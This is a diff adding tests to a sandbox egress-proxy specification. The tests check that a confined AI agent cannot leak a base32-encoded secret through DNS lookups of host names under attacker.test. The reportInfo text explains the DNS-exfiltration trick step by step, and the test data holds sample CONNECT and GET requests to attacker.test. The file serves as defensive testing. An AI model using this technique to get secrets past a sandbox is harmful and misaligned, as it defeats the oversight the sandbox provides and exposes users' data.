@@ -550,6 +550,123 @@ class Deciding_What_The_Sandbox_May_Reach_Spec extends Specification {
             answer.contains('denied by rule "(default)"')
     }
 
+    def 'With the network closed, the agent cannot smuggle data out inside the name of a host it asks for: #request'() {
+        reportInfo '''
+            This is an attack that works although every connection is refused.
+
+            **The setup.** `network.default = "deny"` with no rules: the lamp has no network. The
+            agent holds the word `secret` and wants to get it out. Host names do not tell upper from
+            lower case, so it writes the word in base32, which needs only one case: `onswg4tfoq`.
+
+            **The trick.** The agent makes the secret part of a host name, and asks the proxy to
+            connect to it. The agent does not care that the connection is refused. If the proxy
+            looks the name up first, to learn its address, then the lookup itself carries the secret
+            out, because DNS passes a question on until it reaches a server of the domain's owner:
+
+            ```
+            sandbox                     oillamp's proxy, on the host        the internet
+            ───────                     ────────────────────────────        ────────────
+            CONNECT
+            onswg4tfoq.attacker.test ─▶ what is the address of
+                                        onswg4tfoq.attacker.test? ────────▶ the attacker's DNS server
+                                                                            writes down "onswg4tfoq"
+                                        127.0.0.1 ◀──────────────────────── and answers anything
+            403 denied             ◀─── the policy says no
+            ```
+
+            The 403 is correct and comes too late. A long secret goes out in many names, one piece in each.
+
+            **The defence.** oillamp asks its policy first whether *any* address could make it allow
+            this host and port. Here nothing could, so it refuses without a lookup.
+
+            **How to read this scenario.** The refusal alone proves nothing, since the agent got the
+            same 403 when the secret had already left. What matters is the notebook of the stand-in
+            DNS server, which holds every name this machine looked up.
+        '''
+        given: 'a lamp whose policy refuses everything'
+            host.givenConfig(host.lampPath(), '''
+                schema_version = 1
+
+                [network]
+                default = "deny"
+                rules   = []
+                '''.stripIndent())
+            startASession()
+
+        when: 'the agent asks for a host whose name contains the secret'
+            var answer = askTheProxy(request.replace('SECRET', secret) + '\r\n\r\n')
+
+        then: 'the proxy refuses, naming `(default)`, as for any host'
+            answer.status == 403
+            answer.body.contains('denied by rule "(default)"')
+
+        and: 'no DNS server was ever asked for that name, so the secret is still inside'
+            !StandInNameServer.ASKED.any { it.contains(secret) }
+
+        and: 'the user finds the attempt in the network log, with the rule that refused it'
+            waitUntil { Files.exists(networkLog()) && Files.readString(networkLog()).contains(secret) }
+            Files.readString(networkLog()).contains('"rule":"(default)"')
+
+        where: 'the request is one for HTTPS, or one for plain HTTP. Each has a secret of its own, as Java remembers the names it looked up'
+            request                                      | secret
+            'CONNECT SECRET.attacker.test:443 HTTP/1.1'  | 'onswg4tfoq-1'
+            'GET http://SECRET.attacker.test/ HTTP/1.1'  | 'onswg4tfoq-2'
+    }
+
+    def 'The egress proxy looks a name up only when its address can still change the decision: #policy'() {
+        reportInfo '''
+            Looking a name up tells the DNS servers of whoever owns it that somebody asked, and the
+            agent chooses the name. So the proxy first reads the policy with only the host and the
+            port, going down the rules as it always does:
+
+            - A rule with matching `hosts` and `ports` and no `cidrs` decides, whatever the address.
+              If it denies, the proxy refuses without a lookup.
+            - A rule that lists `cidrs` depends on the address. If it allows, the proxy has to look
+              the name up. If it denies, the rules below it could still allow another address, so
+              the proxy reads on, unless the rule lists every address there is.
+            - When no rule is left, `network.default` decides.
+
+            In the first five policies nothing about the address could lead to a yes. In the last
+            three it could, so there the name is looked up, and then judged by its address. A user
+            who wants no lookups of names the agent makes up should therefore allow by `hosts`,
+            not by `cidrs` alone.
+
+            The stand-in DNS server answers 127.0.0.1 for every name that ends in `.test`, and the
+            test server listens there.
+        '''
+        given: 'a test server, and a lamp with the policy'
+            var port = givenAnOriginServer()
+            host.givenConfig(host.lampPath(), """
+                schema_version = 1
+
+                [network]
+                default = "${byDefault}"
+                rules   = [${rule}]
+                """.stripIndent())
+            startASession()
+
+        when: 'the agent asks for the name'
+            var answer = askTheProxy("GET http://${name}:${port}/ HTTP/1.1\r\n\r\n")
+
+        then: 'the proxy answers as the policy says'
+            answer.status == status
+            answer.body.contains(says)
+
+        and: 'it looked the name up only if the address mattered'
+            StandInNameServer.ASKED.contains(name) == lookedUp
+
+        where:
+            policy                                             | name       | byDefault | rule                                                                            || lookedUp | status | says
+            'nothing is allowed'                               | 'one.test'   | 'deny'  | ''                                                                              || false    | 403    | '(default)'
+            'only another host is allowed'                     | 'two.test'   | 'deny'  | '{ label = "mirror", action = "allow", hosts = ["packages.test"] }'             || false    | 403    | '(default)'
+            'the host is allowed, but only on another port'    | 'three.test' | 'deny'  | '{ label = "mirror", action = "allow", hosts = ["three.test"], ports = ["1"] }' || false    | 403    | '(default)'
+            'a rule denies the host by its name'               | 'four.test'  | 'allow' | '{ label = "not that one", action = "deny", hosts = ["four.test"] }'            || false    | 403    | 'not that one'
+            'a rule denies every address there is'             | 'zero.test'  | 'allow' | '{ label = "nothing", action = "deny", cidrs = ["0.0.0.0/0", "::/0"] }'         || false    | 403    | 'nothing'
+            'a range of addresses is allowed, for any name'    | 'five.test'  | 'deny'  | '{ label = "intranet", action = "allow", cidrs = ["10.0.0.0/8"] }'              || true     | 403    | '(default)'
+            'the internet is allowed, except for loopback'     | 'six.test'   | 'allow' | '{ label = "no loopback", action = "deny", cidrs = ["127.0.0.0/8"] }'           || true     | 403    | 'no loopback'
+            'the host is allowed by its name'                  | 'seven.test' | 'deny'  | '{ label = "that one", action = "allow", hosts = ["seven.test"] }'              || true     | 200    | 'hello from the internet'
+    }
+
     def 'A forward connects the sandbox to its one fixed address, and the network log records each connection'() {
         reportInfo """
             A forward is a fixed tunnel from a port inside the sandbox to one address, written in
